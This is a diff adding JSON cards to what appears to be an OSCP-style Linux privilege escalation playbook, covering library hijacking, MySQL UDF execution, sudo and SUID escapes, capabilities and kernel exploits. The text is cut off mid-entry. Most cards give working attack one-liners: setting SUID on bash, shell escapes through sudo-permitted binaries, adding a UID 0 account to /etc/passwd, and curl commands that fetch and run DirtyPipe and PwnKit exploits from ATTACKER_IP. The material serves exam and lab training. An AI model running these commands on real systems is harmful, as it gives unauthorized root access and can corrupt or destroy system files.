+    "when": "A root timer whose service executes something you can write or hijack, or a writable unit you can also get started - exploit it and confirm"
+   },
+   {
+    "set": "done_none",
+    "when": "Timers are distribution defaults only, no unit file is writable, and nothing they execute is under your control - COMPLETE, check cron and pspy"
+   },
+   {
+    "set": "review",
+    "when": "A promising unit exists but you cannot read it, or you can write a unit but have no way to trigger a reload - unresolved, not cleared"
+   },
+   {
+    "set": "blocked",
+    "when": "systemd is absent or systemctl will not talk to the manager from this shell - use the cron card and pspy instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "find / -writable -name '*.timer' 2>/dev/null",
+    "explanation": "Writable timer files, which let you change the schedule - useful when a daily job would otherwise fall outside your exam window"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-36e",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Python library hijacking",
+  "description": "If a root script imports a Python module and you can write to a directory in Python's module search path, create a malicious module with the same name.",
+  "commands": [
+   {
+    "cmd": "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
+    "explanation": "The interpreter's module search path, in order. Order is the whole point - a writable directory earlier in the list wins over the real module",
+    "note": "This prints the path for YOUR invocation. A script run by root, by cron, or through sudo can have a different sys.path, and sudo's secure_path and Python's own isolation flags change it, so confirm against how the script is actually executed."
+   },
+   {
+    "cmd": "find / -writable -name '*.py' 2>/dev/null | grep -v proc",
+    "explanation": "Writable Python files anywhere on the box, which is the other way in: edit a module the script already imports rather than shadowing it"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc: Python Lib Hijacking",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-python-library-hijacking/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether a privileged Python script imports a module you can supply, by writing to a directory that appears in the interpreter's search path before the real module.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A specific privileged Python script, and knowledge of what it imports",
+    "need": "shell"
+   }
+  ],
+  "expected": "sys.path prints one directory per line, starting with the script's own directory or an empty string for the current directory, then the standard library paths and the site-packages directories. The writable sweep prints .py paths, usually all under your own home directory, and nothing more.",
+  "interpretation": "The mechanism is import resolution order: Python walks sys.path in order and takes the first match, so if any directory listed before the module's real home is writable by you, you own that import. The highest-value entry is the first one, which is the directory containing the script being run - if the privileged script lives somewhere you can write, you do not need the rest of this card. The trap that costs the most time is reading your own sys.path and assuming it applies. The path depends on the interpreter, on the script's location, and on how it was launched: a root cron job, a sudo rule with secure_path, and your interactive shell can all produce different lists. Work out how the script is actually invoked and reason about that path. The second route is simpler and often overlooked - if a module the script already imports is itself writable, you do not need to shadow anything, you just add a line to it. Note also that writing an importable module escalates nothing until the privileged script next runs, so you need either a schedule you can wait out or a sudo rule you can invoke yourself, and that distinction decides whether this is a usable route at all. Finally, the same logic applies to any interpreter with a search path, so a writable entry in Ruby's load path or PHP's include path is the same finding in a different language.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A writable directory ahead of the real module in the relevant search path, or a writable module the script already imports - plant the code and trigger the script"
+   },
+   {
+    "set": "done_none",
+    "when": "The search path holds nothing writable and no imported module is writable - COMPLETE, this route is closed"
+   },
+   {
+    "set": "review",
+    "when": "You only checked your own sys.path, or you cannot tell how the privileged script is launched - resolve that before clearing it"
+   },
+   {
+    "set": "blocked",
+    "when": "You can plant the module but have no way to make the privileged script run - record it and look for a trigger elsewhere"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo 'import os; os.system(\"chmod +s /bin/bash\")' > /writable/path/module_name.py",
+    "explanation": "Place the hijacking module. It must be named exactly as the script imports it, and it runs on import - this payload makes bash SUID so you can then run /bin/bash -p",
+    "note": "/writable/path and module_name are placeholders - substitute the directory that actually appears in the path and the exact module name the script imports. Setting the SUID bit on /bin/bash is loud and persistent, so take your shell and note what you changed."
+   },
+   {
+    "cmd": "ls -la /usr/lib/python3*/",
+    "explanation": "Permissions on the system library directories, to see whether the real module locations are writable at all"
+   }
+  ],
+  "conditional": {
+   "when": "you have already found a Python script that runs as another user - from sudo -l, a cron job, a systemd timer or pspy. Without such a script there is nothing here to hijack"
+  }
+ },
+ {
+  "id": "v3-sa-36f",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "MySQL running as root — UDF exploitation",
+  "description": "If MySQL runs as root and you have MySQL credentials, load a user-defined function (UDF) to execute system commands as root.",
+  "commands": [
+   {
+    "cmd": "mysql -u root -p -e \"SELECT @@plugin_dir;\"",
+    "explanation": "Where the server will load plugin libraries from. Check who owns that directory and whether you can write to it, because that is the real precondition",
+    "note": "-p with no value makes mysql prompt, which needs a PTY. On a dumb reverse shell either upgrade the shell or put the password straight after -p with no space."
+   },
+   {
+    "cmd": "mysql -u root -p -e \"SELECT * FROM mysql.func;\"",
+    "explanation": "Functions already registered. On a box someone has worked on before, sys_exec may already be there and you can skip straight to using it"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether a MySQL or MariaDB instance you can authenticate to is running as root and will execute system commands for you through a user-defined function.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Working database credentials, and confirmation from ps that the daemon runs as root rather than as the mysql user - if it runs as mysql, this gets you that account at best",
+    "need": "cred"
+   },
+   {
+    "text": "The UDF shared library needs to be in the plugin directory, which normally means you can write there or can get MySQL to write it for you"
+   }
+  ],
+  "expected": "The plugin_dir query prints a single value, typically /usr/lib/mysql/plugin/. The mysql.func query prints an empty set on a clean install, or rows naming functions and the library they came from. CREATE FUNCTION either returns silently or errors with a message about the library not being found or the symbol being absent. sys_exec returns an integer exit status, not command output.",
+  "interpretation": "Two preconditions decide this entirely, and both are easy to assume rather than check. First, which account the daemon runs as: distribution packages run it as the mysql user, and on such a box this whole technique gets you the mysql account, not root. Confirm it with ps before investing time. Second, whether the shared library can get into the plugin directory - the library is not part of MySQL, and the directory is normally root-owned, so this is where the route usually dies. The classic workaround of writing the library out of a SELECT ... INTO DUMPFILE is blocked on current servers by secure_file_priv, and when it is blocked the error says so clearly. Read an empty mysql.func as the normal state rather than a problem, and read an existing sys_exec row as a gift. When sys_exec does run, remember it returns only a status code, so a payload that needs output should redirect to a file you can then read. Weigh this card honestly against the rest: finding database credentials is usually valuable for credential reuse against system accounts rather than for UDF execution, so try the password with su first, because it costs one command and works more often than this does.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The daemon runs as root and a UDF is registered or registrable - execute through it and confirm the privileges you actually got"
+   },
+   {
+    "set": "done_none",
+    "when": "MySQL runs as the mysql user, or plugin_dir is not writable and no UDF exists - COMPLETE, this is not the route"
+   },
+   {
+    "set": "review",
+    "when": "Credentials work but you cannot establish the daemon's user, or CREATE FUNCTION errors in a way you have not pinned down - check ps and the error text before deciding"
+   },
+   {
+    "set": "blocked",
+    "when": "No working credentials, or the client needs a PTY you do not have - come back after the credential hunt or after upgrading your shell"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mysql -u root -p -e \"CREATE FUNCTION sys_exec RETURNS INTEGER SONAME 'lib_mysqludf_sys.so';\"",
+    "explanation": "Register the function against a library in the plugin directory. This fails unless the .so is already sitting there with a matching exported symbol",
+    "note": "The library has to exist in plugin_dir first. lib_mysqludf_sys.so is not shipped with MySQL, so you have to build or transfer it and place it there, and that write is usually the step that blocks this route. Newer servers also set secure_file_priv, which stops the old trick of writing the library out of a SELECT."
+   },
+   {
+    "cmd": "mysql -u root -p -e \"SELECT sys_exec('chmod +s /bin/bash');\"",
+    "explanation": "Run a command through the registered function. This payload sets the SUID bit on bash, after which /bin/bash -p gives you a shell with the daemon's privileges",
+    "note": "You get the privileges of the account the daemon runs as - root only if it was started as root. Setting SUID on /bin/bash is persistent and obvious, so take your shell promptly."
+   }
+  ],
+  "conditional": {
+   "when": "a MySQL or MariaDB server is running on the target AND you already hold database credentials for it, usually from a web application config file. Without both, skip this card"
+  }
+ },
+ {
+  "id": "v3-lpe-0",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Linux situational awareness — run FIRST",
+  "description": "Before any privesc tool, gather context manually. Know who you are, what kernel runs, what's listening, who else is logged in, and what's mounted. This takes 60 seconds and shapes your entire approach.",
+  "commands": [
+   {
+    "cmd": "id && whoami && groups",
+    "explanation": "Your UID, GID and every group. Read the group list carefully - docker, lxd, lxc, disk, adm, sudo and shadow are each a route of their own"
+   },
+   {
+    "cmd": "uname -a && cat /etc/os-release",
+    "explanation": "Kernel release and distribution. Record it now, use it last - this is context, not a plan"
+   },
+   {
+    "cmd": "ps auxww | grep -v '\\[' | head -40",
+    "explanation": "Full command lines with kernel threads filtered out. You are looking for root-owned services, custom scripts and anything that does not belong on a stock install",
+    "note": "head -40 truncates, so on a busy box rerun without it, or grep for root, before deciding nothing custom is running."
+   },
+   {
+    "cmd": "ss -tulnp 2>/dev/null || netstat -tulnp 2>/dev/null",
+    "explanation": "Listening sockets, with a netstat fallback. The 127.0.0.1 rows are services your port scan could never see"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "linux-smart-enumeration",
+    "url": "https://github.com/diego-treitos/linux-smart-enumeration"
+   },
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   },
+   {
+    "label": "Linux PrivEsc: Automated Script",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-automated-script/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Build the picture that decides every later choice: who you are, what groups you hold, what is running, what is listening, and what is mounted.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "id prints uid, gid and the groups= list. uname prints one line and /etc/os-release prints NAME, VERSION and ID keys. The process list prints a USER, PID and COMMAND table where the command column holds full paths and arguments. ss prints Netid, State and Local Address:Port rows. df and mount print filesystem tables.",
+  "interpretation": "This is sixty seconds that prevents an hour of pointless work, and the most valuable line in it is the group list. Membership of docker, lxd or lxc is effectively root and has its own card. disk means you can read the raw device and so any file on it, including /etc/shadow. adm means you can read the logs. sudo or wheel means sudo -l is the very next thing you run. shadow means you can read the hashes directly. If none of those appear, note it and move on rather than re-reading id. From the process list, the useful observations are a service running as root that is not part of the distribution, a script invoked by an interpreter with a path under /opt or /usr/local, and a process whose command line contains a password - which happens more than it should. From the socket list, pull out the loopback-only services. Two cautions. The process list is a snapshot, so anything short-lived is invisible here and pspy is the tool for that. And the kernel version is the most over-used piece of information in Linux privilege escalation: write it down, then work the configuration vectors, because a version match is not an exploitable kernel and a failed kernel exploit can panic the box and cost you a revert. A clean run of this card never yields nothing - at minimum you now know your groups and what is listening - so treat it as the map and tick it off.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An interesting group, a non-standard root process, or a loopback-only service - go straight to the matching card"
+   },
+   {
+    "set": "done_none",
+    "when": "Everything ran and the picture is an ordinary single-user box with no interesting groups and nothing custom running - COMPLETE, continue with the enumeration cards in order"
+   },
+   {
+    "set": "review",
+    "when": "Output was truncated by the head limit, or neither ss nor netstat is present - rerun unfiltered before drawing conclusions"
+   },
+   {
+    "set": "blocked",
+    "when": "The shell is too restricted to run even these - upgrade to a PTY first, because nothing else on this phase will work either"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ip a && ip route && cat /etc/resolv.conf",
+    "explanation": "Interfaces, routes and DNS. A second interface means there is somewhere to pivot to, and the resolver often names the domain"
+   },
+   {
+    "cmd": "df -h && mount | grep -v cgroup",
+    "explanation": "Mounted filesystems. NFS mounts, unusual mount points and anything mounted without nosuid are each worth a second look"
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-1",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "GTFOBins sudo exploitation — common binaries",
+  "description": "If sudo -l shows ANY binary, check GTFOBins immediately. These are the most common OSCP sudo privesc vectors with exact syntax. NOPASSWD entries are gold.",
+  "commands": [
+   {
+    "cmd": "sudo vim -c ':!sh'",
+    "explanation": "vim: -c runs an ex command as the editor starts, and :! shells out. Works the same for vi, vim.basic and rvim"
+   },
+   {
+    "cmd": "sudo find / -exec /bin/sh \\; -quit",
+    "explanation": "find: -exec runs a command with find's privileges, and -quit stops after the first match so you get one shell rather than one per file"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc: Abusing SUDO",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-exploiting-sudo-rights/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Look up the exact escape syntax for the sudo-permitted binaries that come up most often, once sudo -l has told you which binary you have.",
+  "env": "linux",
+  "expected": "Each of these drops you straight to a shell prompt. Confirm it with id - you want uid=0(root), or the uid of whichever account the sudo rule named. vim and git land you in a shell inside a program, so expect the terminal to look odd until you exit cleanly.",
+  "interpretation": "None of these are checks - they are lookups keyed on what sudo -l told you, and running one against a binary sudo does not permit just produces a password prompt or a refusal. So read the rule first and match it exactly: the binary, the path, and whether arguments are pinned. Three things decide whether the one-liner works. If the rule pins arguments, you cannot append your own, and GTFOBins syntax will be refused outright - look instead for a wildcard in the pinned command, or read the script it runs. If the rule names a run-as user other than root, you get that user's shell, which is a lateral move. And if the rule is not NOPASSWD you need this account's password, which on a shell from a web exploit you usually do not have. When the shell appears, check id immediately, because several of these can silently drop privileges: a shell spawned without -p may reset the effective UID, and if id shows your own user, that is the reason. Finally, GTFOBins has an entry for far more binaries than these six, and the entries distinguish sudo, SUID and capability contexts - look up the actual binary name rather than reaching for the closest of these, because the syntax for the same tool differs between those contexts.",
+  "alternatives": [
+   {
+    "cmd": "sudo awk 'BEGIN {system(\"/bin/sh\")}'",
+    "explanation": "awk: the BEGIN block runs before any input is read, and system() does the rest",
+    "note": "Quote it exactly as written. Shells differ in how they handle the nested quotes, and a mangled program is the usual reason this fails."
+   },
+   {
+    "cmd": "sudo python3 -c 'import os;os.system(\"/bin/sh\")'",
+    "explanation": "python3: os.system spawns the shell. Also works with python and python2 where those exist",
+    "note": "Only the interpreter sudo actually permits. If the rule names python3, running python will be refused."
+   },
+   {
+    "cmd": "sudo env /bin/sh",
+    "explanation": "env: it exists to run a command in a modified environment, so it will run a shell for you with no modification at all"
+   },
+   {
+    "cmd": "sudo PAGER='sh -c \"exec sh 0<&1\"' git -p help",
+    "explanation": "git: the pager is a command git runs for you, so setting PAGER and asking for paged help gives you a shell",
+    "note": "git -p is what forces the pager. Some builds also need the pager not to be set to cat elsewhere in the environment."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-2",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "SUID exploitation by binary name",
+  "description": "SUID binaries run as the file owner. Standard ones (ping, su, mount) are normal. Focus on custom or uncommon SUID binaries — they're the intended privesc vector.",
+  "commands": [
+   {
+    "cmd": "/bin/bash -p",
+    "explanation": "bash with the SUID bit: -p stops bash from dropping the elevated effective UID, which is exactly what it does without the flag"
+   },
+   {
+    "cmd": "find / -exec /bin/sh -p \\; -quit",
+    "explanation": "find with the SUID bit: -exec runs the shell, and -p again keeps the privileges that find passed down"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc using SUID Binaries",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-suid-binaries/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Look up what to do with a specific SUID binary once the SUID sweep has named it, including how to approach a custom one with no public entry.",
+  "env": "linux",
+  "expected": "The shell one-liners return a prompt where id reports a non-zero euid, typically euid=0(root), while uid stays as your own user - that is normal and expected for SUID. strings prints readable text from the binary, usually including format strings, library symbols and any command it shells out to.",
+  "interpretation": "The whole card hinges on one distinction the SUID sweep should already have given you: standard binaries versus everything else. ping, su, mount, umount, passwd, chsh, chfn, newgrp, gpasswd, pkexec and fusermount are SUID on a stock install and none of them is a finding. A SUID bash, a SUID find, a SUID interpreter, or anything under /usr/local or /opt is the lead. Before trying any payload, check the owner: SUID on a file owned by a service account gives you that account, not root, and that is still useful but it is not the box. The detail that trips people up is the -p flag. bash deliberately drops a SUID effective UID unless invoked with -p, and dash and other shells behave differently again, so if a technique appears to work but id shows your own user, the missing -p is almost always the reason. For a custom binary, strings is the start of a short investigation rather than an exploit: what you want is a command called by bare name, which means a PATH hijack, or a file path under a directory you can write, which means replacing what it reads or runs. If it calls something by absolute path and nothing it touches is writable, it is probably not the route, and ltrace or the shared-library card is where to look next. Anything that edits /etc/passwd is loud and permanent on an exam box - stage it, keep a copy of the original, and get your proof as soon as you have the account.",
+  "alternatives": [
+   {
+    "cmd": "nmap --interactive\n!sh",
+    "explanation": "Very old nmap only: interactive mode offers a prompt, and !sh escapes to a shell from it. The second line is typed at the nmap> prompt, not on the command line",
+    "note": "Interactive mode exists only in nmap roughly 2.02 to 5.21 and was removed afterwards, so this applies to an ancient build and nothing else. The --reason flag makes no difference here."
+   },
+   {
+    "cmd": "cp /etc/passwd /tmp/p && echo \"pwn:$(openssl passwd -1 pwn123):0:0:root:/root:/bin/bash\" >> /tmp/p && cp /tmp/p /etc/passwd && su pwn",
+    "explanation": "SUID cp: you cannot chmod a copy of bash, because chmod is not SUID, so use the privileged cp to overwrite /etc/passwd with a version that has a UID 0 account added, then log into it",
+    "note": "This overwrites a live /etc/passwd, which is destructive if the redirect or the staging copy goes wrong - the command stages the file in /tmp first for that reason. openssl passwd -1 produces an MD5-crypt hash, which some current login stacks no longer accept; if su rejects the new account, that is the likely cause."
+   },
+   {
+    "cmd": "strings /usr/local/bin/suspicious-suid | grep -E '(system|exec|popen|/bin|/tmp)'",
+    "explanation": "A custom SUID binary with no public entry: pull its strings and look for commands invoked by relative path, or paths under /tmp, which are what you hijack",
+    "note": "The grep pattern is a starting point, not a verdict. A relative-path call is only exploitable if the privileged binary is run with a PATH you can influence."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-3",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Capabilities deep exploitation",
+  "description": "Capabilities grant specific root powers without full SUID. cap_setuid = can become root. cap_dac_read_search = can read any file. cap_dac_override = write anywhere.",
+  "commands": [
+   {
+    "cmd": "getcap -r / 2>/dev/null",
+    "explanation": "The whole-filesystem capability sweep. Short output, and the only enumeration step on this card"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc using Capabilities",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-capabilities/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Enumerate the Linux capabilities granted on this box and determine whether any of them hands you root, arbitrary file reads, or arbitrary file writes.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "getcap present and reachable - it lives in /sbin or /usr/sbin, which a non-login shell's PATH often omits"
+   }
+  ],
+  "expected": "One line per file with capabilities, in the form /usr/bin/ping cap_net_raw=ep, and frequently no output at all on a modern install. The exploitation one-liners either return a root shell - confirm with id showing uid=0 - or fail immediately with a permissions error, which means the capability is not there.",
+  "interpretation": "Capabilities split root's powers into pieces, so read the specific capability rather than treating any output as a win. cap_net_raw on ping and cap_net_bind_service on a web server are how the system is meant to look. The ones that matter are few: cap_setuid on anything that can execute code is a direct root shell; cap_dac_read_search reads any file regardless of permissions, which gets you /etc/shadow and root's private keys even though you never become root; cap_dac_override writes any file, so /etc/passwd, a sudoers drop-in or a root cron script are all in reach; and cap_sys_admin or cap_sys_ptrace are broad enough to be worth researching if you see them. Check the suffix too - a capability must be effective, shown by the e in =ep, to do what you expect, and a permitted-only capability on a non-capability-aware binary will not fire. The practical pitfall is the opposite of a false positive: getcap is usually in /sbin, so a bare getcap in a limited shell returns command not found, which is easy to misread as no capabilities. Tell the two apart before recording a negative, and use the fully qualified path on the capabilities enumeration card if in doubt. A genuinely empty sweep is a complete result and a common one.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "cap_setuid, cap_dac_override, cap_dac_read_search or another broad capability on a usable binary - exploit it and confirm with id"
+   },
+   {
+    "set": "done_none",
+    "when": "The sweep ran and returned nothing, or only the standard network capabilities - COMPLETE, capabilities are not the route here"
+   },
+   {
+    "set": "review",
+    "when": "getcap was not found on PATH, or the shell is restricted enough that the sweep may have been incomplete - retry with the full path"
+   },
+   {
+    "set": "blocked",
+    "when": "getcap is genuinely not installed - note that this vector is untested and lean on LinPEAS, which reads the attributes itself"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 -c 'import os;os.setuid(0);os.system(\"/bin/bash\")'",
+    "explanation": "cap_setuid on python3: set the real UID to 0, then exec a shell",
+    "note": "Only after getcap has shown cap_setuid on that exact interpreter. Without the capability it fails with an operation-not-permitted error."
+   },
+   {
+    "cmd": "perl -e 'use POSIX qw(setuid);setuid(0);exec \"/bin/bash\";'",
+    "explanation": "cap_setuid on perl: the same move through POSIX::setuid",
+    "note": "Same precondition. Check the path getcap reported, because the capability is on a specific binary and not on every perl on the box."
+   },
+   {
+    "cmd": "node -e 'process.setuid(0);require(\"child_process\").execSync(\"/bin/bash\",{stdio:\"inherit\"})'",
+    "explanation": "cap_setuid on node: set the process UID, then exec a shell with the terminal inherited so it is usable",
+    "note": "Same precondition, and node is often absent entirely."
+   },
+   {
+    "cmd": "/usr/bin/vim.basic /etc/shadow",
+    "explanation": "cap_dac_read_search or cap_dac_override on vim: open any file on the box directly, /etc/shadow and root's SSH keys included. dac_read_search reads, dac_override also writes",
+    "note": "The path is the Debian-style vim binary. Substitute whatever getcap actually named, and expect vim to behave badly without a PTY."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-4",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Kernel exploits by version",
+  "description": "Match kernel version from uname -a to known exploits. Kernel exploits are the 'nuclear option' — try other methods first but know these for when nothing else works.",
+  "commands": [
+   {
+    "cmd": "uname -r",
+    "explanation": "The exact kernel release. You need the full string, including the distribution's build suffix, because that suffix is what tells you about backported patches"
+   },
+   {
+    "cmd": "searchsploit linux kernel $(uname -r | cut -d'-' -f1) privilege escalation",
+    "explanation": "[KALI] Search Exploit-DB for local privilege escalation entries matching the upstream version, with the build suffix stripped off",
+    "note": "Runs on Kali. searchsploit matches on text, so it both misses entries phrased differently and returns hits for versions that only look similar - read each result rather than trusting the match."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "linux-exploit-suggester",
+    "url": "https://github.com/The-Z-Labs/linux-exploit-suggester"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether a known local exploit plausibly applies to this kernel or to a vulnerable SUID component, as a last resort once the configuration vectors are genuinely exhausted.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Every configuration vector already worked - sudo, SUID, capabilities, cron and timers, writable files, credentials, groups. This card is the last resort, not a shortcut",
+    "need": "shell"
+   },
+   {
+    "text": "The exact kernel release and the distribution version, and for a compiled exploit either a compiler on the target or a matching toolchain on Kali"
+   }
+  ],
+  "expected": "uname -r prints one line such as 5.4.0-109-generic. searchsploit prints a table of exploit titles and paths, or \"Exploits: No Results\". A successful local exploit returns a root shell or a root-owned process where id shows uid=0; an unsuccessful one typically prints nothing useful, segfaults, or hangs, and in the worst case leaves the kernel unstable.",
+  "interpretation": "Be honest about why this card is near the end. A version match is necessary and nowhere close to sufficient: distributions backport security fixes while leaving the version string alone, so a 5.4.0-109 kernel can be patched against everything a search returns for 5.4, and the only way to find out is to run the exploit. That is the problem, because a failed kernel exploit is not a free experiment - it can panic the box or leave it in a state where services are dead, which costs you a revert, any shell you had, and any unsaved work. On exam machines these are almost never the intended route, and the one you reach for because nothing else worked is usually the one that eats an hour. So work the configuration cards to exhaustion first, and when you do come here, prefer exploits that are precise and reversible over the historic race conditions. Read the candidates critically. Check the affected range against the full version including the build suffix, prefer an exploit that reports a clear failure over one that hangs, and understand what it does before running it. Note too that not everything on this card is a kernel bug - PwnKit is a flaw in a SUID userspace component, which means uname tells you nothing about it and the check is whether pkexec is present and unpatched. A clean, careful answer of \"no credible match\" is a real result here, and it should send you back to re-read your enumeration rather than forward into a crash.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An exploit ran and returned root - capture proof immediately, because the box may not be stable"
+   },
+   {
+    "set": "done_none",
+    "when": "Kernel and distribution recorded, searches run, and nothing credible matches this patch level - COMPLETE, go back and re-read your enumeration output"
+   },
+   {
+    "set": "review",
+    "when": "Candidates exist but you cannot tell whether the distribution has backported the fix - treat them as unverified and keep working the configuration vectors"
+   },
+   {
+    "set": "blocked",
+    "when": "No compiler and no way to transfer a binary, or an attempt destabilised the box - revert, and do not spend further time here"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -L http://ATTACKER_IP/CVE-2022-0847.py -o /tmp/dirtypipe.py && python3 /tmp/dirtypipe.py",
+    "explanation": "DirtyPipe, CVE-2022-0847: affects kernels from 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes, and lets an unprivileged process overwrite data in read-only files",
+    "note": "A Python exploit needs python3 on the target. DirtyPipe writes into page cache backed by a read-only file, which can corrupt the file it targets, so prefer variants that restore it and expect to have to revert the box if it goes wrong."
+   },
+   {
+    "cmd": "curl -L http://ATTACKER_IP/PwnKit -o /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
+    "explanation": "PwnKit, CVE-2021-4034: an argv handling bug in polkit's pkexec, not a kernel bug at all, so the kernel version tells you nothing about it. It needs pkexec to be present, SUID and unpatched",
+    "note": "Check first that /usr/bin/pkexec exists and is SUID. Distributions patched this quickly, and the patched binary is indistinguishable by filename, so a failure here does not mean the exploit was wrong - just that it is fixed."
+   },
+   {
+    "cmd": "gcc -pthread dirty.c -o dirty -lcrypt && ./dirty",
